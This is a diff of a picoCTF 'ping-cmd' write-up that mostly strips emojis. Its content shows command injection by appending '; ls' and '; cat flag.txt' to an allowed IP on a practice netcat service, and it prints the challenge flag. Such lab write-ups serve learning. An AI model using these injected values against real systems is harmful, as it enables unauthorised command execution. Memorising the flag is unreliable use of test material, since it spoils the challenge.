@@ -1,7 +1,7 @@
 ---
 title: "ping-cmd"
 ctf: "picoCTF"
-category: "General"
+category: "[[General]]"
 points: 100
 difficulty: "Easy"
 status: "Solved"
@@ -27,7 +27,7 @@ date: "2026-06-30"
 
 ---
 
-## 🔍 Initial Triage & Recon
+##  Initial Triage & Recon
 
 ### 1. Basic Findings
 - After connecting to the netcat port provided it says that the only ip it can ping into is google's IP, now the problem is after entering google's IP the netcat port closes automatically. 
@@ -42,7 +42,7 @@ PING 8.8.8.8 (8.8.8.8) 56(84) bytes of data.
 
 ---
 
-## 💡 Solution Path
+##  Solution Path
 
 ### Step 1: Analysis
 *After establishing a connection thru netcat, I observed 2 things.*
@@ -55,7 +55,7 @@ PING 8.8.8.8 (8.8.8.8) 56(84) bytes of data.
 *After knowing that I can run multiple commands at the same time, I tried to use the 'ls' command to list the files that are present inside the netcat server, and it worked, it then listed files inside* 
 
 ```bash
-❯ nc mysterious-sea.picoctf.net 57334
+ nc mysterious-sea.picoctf.net 57334
 Enter an IP address to ping! (We have tight security because we only allow '8.8.8.8'): 8.8.8.8; ls
 PING 8.8.8.8 (8.8.8.8) 56(84) bytes of data.
 64 bytes from 8.8.8.8: icmp_seq=1 ttl=115 time=9.47 ms
@@ -72,7 +72,7 @@ script.sh
 *After listing all the files inside the server, I then figured out that there is a 'flag.txt' inside, I then used cat command to know the content inside that text file* 
 
 ```bash
-❯ nc mysterious-sea.picoctf.net 57334
+ nc mysterious-sea.picoctf.net 57334
 Enter an IP address to ping! (We have tight security because we only allow '8.8.8.8'): 8.8.8.8; cat flag.txt
 PING 8.8.8.8 (8.8.8.8) 56(84) bytes of data.
 64 bytes from 8.8.8.8: icmp_seq=1 ttl=115 time=9.46 ms
@@ -86,7 +86,7 @@ picoCTF{p1nG_c0mm@nd_3xpL0it_su33essFuL_b75fc848}
 
 ---
 
-## 🏁 Flag
+##  Flag
 ```txt
 picoCTF{p1nG_c0mm@nd_3xpL0it_su33essFuL_b75fc848}
 ```
